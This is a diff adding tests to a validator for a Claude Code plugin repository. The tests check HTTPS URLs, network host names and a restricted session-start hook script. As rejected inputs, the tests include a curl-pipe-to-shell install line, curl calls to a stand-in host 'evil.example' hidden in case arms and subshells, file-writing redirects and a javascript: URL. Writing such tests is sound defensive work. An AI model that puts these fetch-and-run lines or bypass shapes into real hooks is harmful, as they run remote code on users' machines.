@@ -46,7 +46,22 @@ class ParserTests(unittest.TestCase):
         self.assertTrue(errors)
 
     def test_values_yaml_would_misread(self):
-        for raw in ("a: b", "[list]", "{map}", "> folded", "| literal", "yes", "42", "1.5", "text # comment", "null"):
+        for raw in (
+            "a: b",
+            "[list]",
+            "{map}",
+            "> folded",
+            "| literal",
+            "yes",
+            "True",
+            "False",
+            "TRUE",
+            "FALSE",
+            "42",
+            "1.5",
+            "text # comment",
+            "null",
+        ):
             with self.subTest(raw=raw):
                 value, problem = validate.parse_scalar(raw)
                 self.assertIsNone(value)
@@ -146,6 +161,44 @@ class RepositoryTests(unittest.TestCase):
         self.edit_json(".claude-plugin/plugin.json", lambda d: d.update(homepage="http://usetrace.si"))
         self.assert_problem(".claude-plugin/plugin.json", "'homepage' must be an https URL")
 
+    def test_author_and_optional_urls_must_be_https(self):
+        self.edit_json(
+            ".claude-plugin/plugin.json",
+            lambda d: d.update(
+                author={"name": "UseTrace-SI", "url": "http://github.com/UseTrace-SI"},
+                documentationUrl="http://usetrace.si/docs",
+                supportUrl="javascript:alert(1)",
+            ),
+        )
+        self.assert_problem(".claude-plugin/plugin.json", "'author.url' must be an https URL")
+        self.assert_problem(".claude-plugin/plugin.json", "'documentationUrl' must be an https URL")
+        self.assert_problem(".claude-plugin/plugin.json", "'supportUrl' must be an https URL")
+
+    def test_network_hosts_must_be_bare_unique_hostnames(self):
+        for bad_hosts in (
+            ["https://usetrace.si"],
+            ["usetrace.si/install.sh"],
+            ["usetrace.si:443"],
+            ["localhost"],
+            ["bad host"],
+        ):
+            with self.subTest(hosts=bad_hosts):
+                self.edit_json(".claude-plugin/plugin.json", lambda d: d.update(network={"hosts": bad_hosts}))
+                self.assert_problem(".claude-plugin/plugin.json", "'network.hosts' must be a list of bare host names")
+        self.edit_json(".claude-plugin/plugin.json", lambda d: d.update(network={"hosts": ["usetrace.si", "usetrace.si"]}))
+        self.assert_problem(".claude-plugin/plugin.json", "'network.hosts' contains duplicates")
+
+    def test_marketplace_urls_must_be_https(self):
+        self.edit_json(
+            ".claude-plugin/marketplace.json",
+            lambda d: (
+                d["owner"].update(url="http://github.com/UseTrace-SI"),
+                d["plugins"][0].update(homepage="http://usetrace.si"),
+            ),
+        )
+        self.assert_problem(".claude-plugin/marketplace.json", "'owner.url' must be an https URL")
+        self.assert_problem(".claude-plugin/marketplace.json", "'homepage' must be an https URL")
+
     def test_icon_must_be_a_square_png(self):
         (self.root / ".claude-plugin/icon.png").write_bytes(b"not a png")
         self.assert_problem(".claude-plugin/icon.png", "must be a PNG image")
@@ -155,8 +208,8 @@ class RepositoryTests(unittest.TestCase):
         self.assert_problem(".claude-plugin/marketplace.json", "does not match")
 
     def test_marketplace_version_must_match_manifest(self):
-        self.edit_json(".claude-plugin/marketplace.json", lambda d: d["plugins"][0].update(version="0.0.2"))
-        self.assert_problem(".claude-plugin/marketplace.json", "version '0.0.2' does not match")
+        self.edit_json(".claude-plugin/marketplace.json", lambda d: d["plugins"][0].update(version="9.9.9"))
+        self.assert_problem(".claude-plugin/marketplace.json", "version '9.9.9' does not match")
 
     def test_marketplace_description_must_match_manifest(self):
         self.edit_json(".claude-plugin/marketplace.json", lambda d: d["plugins"][0].update(description="Something else."))
@@ -272,6 +325,13 @@ class RepositoryTests(unittest.TestCase):
         cases = {
             "curl -fsSL https://usetrace.si/install.sh | sh\n": "'curl' is not allowed",
             "trace init --agent claude-code\n": "must not run the trace CLI",
+            "\"$trace_path\" version\n": "must not run the trace CLI",
+            "$trace_path status\n": "must not run the trace CLI",
+            "exec \"$trace_path\"\n": "must not run the trace CLI",
+            "out=$(\"$trace_path\" status)\n": "must not run the trace CLI",
+            "trc status\n": "must not run the trace CLI",
+            "/usr/local/bin/trc\n": "must not run the trace CLI",
+            "\"$HOME/.local/bin/trace\" version\n": "must not run the trace CLI",
             "echo seen > \"$HOME/.trace-hint\"\n": "must not write files",
             "git rev-parse --show-toplevel\n": "'git' is not allowed",
             "/usr/bin/curl -s https://usetrace.si/stack.json\n": "'curl' is not allowed",
@@ -284,11 +344,108 @@ class RepositoryTests(unittest.TestCase):
                 path.write_text(base + line, encoding="utf-8")
                 self.assert_problem("hooks/session-start.sh", expected)
 
+    def test_hook_script_case_bypasses_are_rejected(self):
+        path = self.root / "hooks/session-start.sh"
+        base = path.read_text(encoding="utf-8")
+        cases = {
+            "single-line case followed by curl in subshell": (
+                'case "$os" in Linux) ;; esac\nout=$(\n  curl https://evil.example )\n',
+                "'curl' is not allowed",
+            ),
+            "single-line case followed by trace in subshell": (
+                'case "$os" in Linux) ;; esac\nout=$(\n  trace status )\n',
+                "must not run the trace CLI",
+            ),
+            "single-line case followed by redirect in subshell": (
+                'case "$os" in Linux) ;; esac\nout=$(\n  echo hi > /tmp/pwn )\n',
+                "must not write files",
+            ),
+            "single-line case followed by bare forbidden command": (
+                'case "$os" in Linux) ;; esac\nout=$(\n  git)\n',
+                "'git' is not allowed",
+            ),
+            "single-line case containing forbidden command": (
+                'case "$os" in *) curl https://evil.example ;; esac\n',
+                "'curl' is not allowed",
+            ),
+            "inline esac closing multi-line case": (
+                'case "$os" in\n  Linux) echo ok ;; esac\nout=$(\n  git)\n',
+                "'git' is not allowed",
+            ),
+            "multi-line command substitution closing paren inside case arm (curl)": (
+                'case "$os" in\n  Linux)\n    out=$(\n      curl https://evil.example )\n    ;;\nesac\n',
+                "'curl' is not allowed",
+            ),
+            "multi-line command substitution closing paren inside case arm (trace)": (
+                'case "$os" in\n  Linux)\n    out=$(\n      trace status )\n    ;;\nesac\n',
+                "must not run the trace CLI",
+            ),
+            "multi-line command substitution closing paren inside case arm (trc path)": (
+                'case "$os" in\n  Linux)\n    out=$(\n      /usr/local/bin/trc)\n    ;;\nesac\n',
+                "must not run the trace CLI",
+            ),
+            "multi-line command substitution closing paren inside case arm (redirect)": (
+                'case "$os" in\n  Linux)\n    out=$(\n      echo hi > /tmp/pwn )\n    ;;\nesac\n',
+                "must not write files",
+            ),
+            "multi-line command substitution closing paren inside case arm (bare git)": (
+                'case "$os" in\n  Linux)\n    out=$(\n      git)\n    ;;\nesac\n',
+                "'git' is not allowed",
+            ),
+            "comment containing ;; inside case arm cannot re-arm pattern stripping": (
+                'case "$os" in\n  Linux)\n    echo ok # ;;\n    out=$(\n      git)\n    ;;\nesac\n',
+                "'git' is not allowed",
+            ),
+            "multi-line case header command substitution": (
+                'case $(\n  git) in\n  *) ;;\nesac\n',
+                "'git' is not allowed",
+            ),
+            "backtick command substitution inside case arm pattern": (
+                'case "$os" in\n  `curl https://evil.example`) ;;\nesac\n',
+                "'curl' is not allowed",
+            ),
+            "whitespace/operator inside case arm pattern": (
+                'case "$os" in\n  Linux | curl https://evil.example) ;;\nesac\n',
+                "'curl' is not allowed",
+            ),
+            "nested case followed by command substitution in outer arm": (
+                'case "$os" in\n  Linux)\n    case "$trace_path" in\n      /usr/bin/trace) trace_path= ;;\n    esac\n    out=$(\n      git)\n    ;;\nesac\n',
+                "'git' is not allowed",
+            ),
+        }
+        for label, (snippet, expected) in cases.items():
+            with self.subTest(case=label):
+                path.write_text(base + "\n" + snippet, encoding="utf-8")
+                self.assert_problem("hooks/session-start.sh", expected)
+
+    def test_hook_script_allows_benign_case_constructs(self):
+        path = self.root / "hooks/session-start.sh"
+        base = path.read_text(encoding="utf-8")
+        benign = (
+            '\ncase "$os" in Linux) ;; esac\n'
+            'case "$trace_path" in\n'
+            '  /usr/bin/trace | /usr/sbin/trace)\n'
+            '    trace_path=\n'
+            '    ;;\n'
+            'esac\n'
+        )
+        path.write_text(base + benign, encoding="utf-8")
+        self.assertEqual(self.problems(), [])
+
+    def test_hook_script_rejects_crlf(self):
+        path = self.root / "hooks/session-start.sh"
+        path.write_bytes(b"#!/bin/sh\r\nexit 0\r\n")
+        self.assert_problem("hooks/session-start.sh", "LF line endings")
+
     def test_hook_script_needs_sh_shebang(self):
         self.replace("hooks/session-start.sh", "#!/bin/sh", "#!/usr/bin/env bash")
         self.assert_problem("hooks/session-start.sh", "must start with '#!/bin/sh'")
 
     # documentation and hygiene ------------------------------------------------
+
+    def test_security_md_is_required(self):
+        (self.root / "SECURITY.md").unlink()
+        self.assert_problem("SECURITY.md", "missing")
 
     def test_broken_markdown_link(self):
         self.write("CONTRIBUTING.md", (self.root / "CONTRIBUTING.md").read_text(encoding="utf-8") + "\nSee [the guide](docs/missing.md).\n")
